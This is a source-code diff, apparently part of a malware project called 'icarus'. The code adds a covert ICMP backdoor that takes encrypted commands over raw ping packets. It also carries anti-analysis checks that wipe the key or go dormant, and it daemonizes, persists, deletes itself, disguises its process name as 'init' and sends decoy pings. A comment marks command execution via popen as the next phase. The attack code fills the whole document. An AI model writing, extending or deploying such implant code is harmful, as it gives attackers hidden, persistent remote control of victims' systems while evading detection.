+        stealth_randomize_procname(NULL, 0);
+#endif
+        return;
+    }
+
+    if (g_dormant) return;
+
+    if (strcmp(cmd, "sleep") == 0) {
+        g_dormant = 1;
+        if (debug) fprintf(stderr, "[icarus] dormant\n");
+#ifndef _WIN32
+        stealth_set_procname("init");
+#endif
+        return;
+    }
+
+    /* Phase 2: popen(cmd) → encrypt → ICMP reply */
+    if (debug)
+        fprintf(stderr, "[icarus] trigger: %s %s (Phase 2)\n", cmd, arg);
+}
+
+/* ================================================================
+ *  ICMP LISTENER
+ * ================================================================ */
+
+static void icmp_listener(int debug) {
+#ifdef _WIN32
+    WSADATA wsa;
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) return;
+#endif
+
+    icarus_sock_t fd = socket(AF_INET, SOCK_RAW, IPPROTO_ICMP);
+    if (fd == ICARUS_BAD_SOCK) {
+        if (debug) perror("[icarus] socket");
+        return;
+    }
+
+    unsigned char buf[BUFF_SIZE], plain[BUFF_SIZE];
+
+    while (1) {
+#ifdef _WIN32
+        int n = recv(fd, (char *)buf, BUFF_SIZE, 0);
+#else
+        ssize_t n = recv(fd, buf, BUFF_SIZE, 0);
+#endif
+        if (n <= 0) continue;
+
+        icarus_ip_t   *ip   = (icarus_ip_t *)buf;
+        int ip_len = ICARUS_IP_IHL(ip);
+        if (n < ip_len + ICARUS_ICMP_LEN) continue;
+
+        icarus_icmp_t *icmp = (icarus_icmp_t *)(buf + ip_len);
+        if (icmp->type != ICMP_TYPE_ECHO) continue;
+
+        unsigned char *payload     = buf + ip_len + ICARUS_ICMP_LEN;
+        int            payload_len = (int)n - ip_len - ICARUS_ICMP_LEN;
+        if (payload_len < CRYPTO_OVERHEAD + 1) continue;
+
+        /* Derive key on the fly, wipe after use */
+        crypto_deobfuscate(g_secret_key, obf_secret, OBF_SECRET_LEN);
+
+        int pt_len = crypto_decrypt(payload, payload_len, plain);
+        if (pt_len > 0) {
+            plain[pt_len] = '\0';
+            handle_command((char *)plain, debug);
+            secure_wipe(plain, (size_t)pt_len);
+        }
+
+        secure_wipe(g_secret_key, sizeof(g_secret_key));
+    }
+
+    icarus_closesock(fd);
+#ifdef _WIN32
+    WSACleanup();
+#endif
+}
+
+/* ================================================================
+ *  MAIN
+ * ================================================================ */
+
+#ifdef _WIN32
+
+int main(int argc, char *argv[]) {
+    (void)argc; (void)argv;
+    stealth_hide_console();
+    while (1) { icmp_listener(0); icarus_sleep(5); }
+    return 0;
+}
+
+#else /* Unix */
+
+#define BACKOFF_INIT   5
+#define BACKOFF_MAX    300
+
+int main(int argc, char *argv[]) {
+    int debug = (argc >= 2 && strcmp(argv[1], "-d") == 0);
+    size_t argv0_len = strlen(argv[0]);
+
+    if (debug) {
+        crypto_deobfuscate(g_secret_key, obf_secret, OBF_SECRET_LEN);
+        if (geteuid() != 0) {
+            fprintf(stderr, "[icarus] need root for raw ICMP socket\n");
+            return 1;
+        }
+        fprintf(stderr, "[icarus] debug — key='%s'\n", g_secret_key);
+        icmp_listener(1);
+        return 0;
+    }
+
+    int threat = anti_analysis_check();
+    if (threat == 2) {
+        secure_wipe(g_secret_key, sizeof(g_secret_key));
+        return 1;
+    }
+    if (threat == 1) g_dormant = 1;
+
+    stealth_daemonize();
+    stealth_persist();
+    stealth_self_delete();
+    stealth_randomize_procname(argv[0], argv0_len);
+
+    int backoff = BACKOFF_INIT;
+
+    while (1) {
+        /* Periodic anti-analysis re-check */
+        int t = anti_analysis_check();
+        if (t == 2) {
+            secure_wipe(g_secret_key, sizeof(g_secret_key));
+            _exit(0);
+        }
+        if (t == 1) g_dormant = 1;
+
+        pid_t pid = fork();
+        if (pid < 0) {
+            icarus_sleep(backoff);
+            if (backoff < BACKOFF_MAX) backoff *= 2;
+            continue;
+        }
+        if (pid == 0) { icmp_listener(0); _exit(0); }
+
+        int status;
+        waitpid(pid, &status, 0);
+
+        /* Decoy: send a legitimate-looking ping between supervisor cycles */
+        if (!g_dormant) send_decoy_ping();
+
+        if (WIFEXITED(status) && WEXITSTATUS(status) == 0)
+            backoff = BACKOFF_INIT;
+        else if (backoff < BACKOFF_MAX)
+            backoff *= 2;
+
+        icarus_sleep(backoff);
+    }
+
+    return 0;
+}
+
+#endif /* _WIN32 */
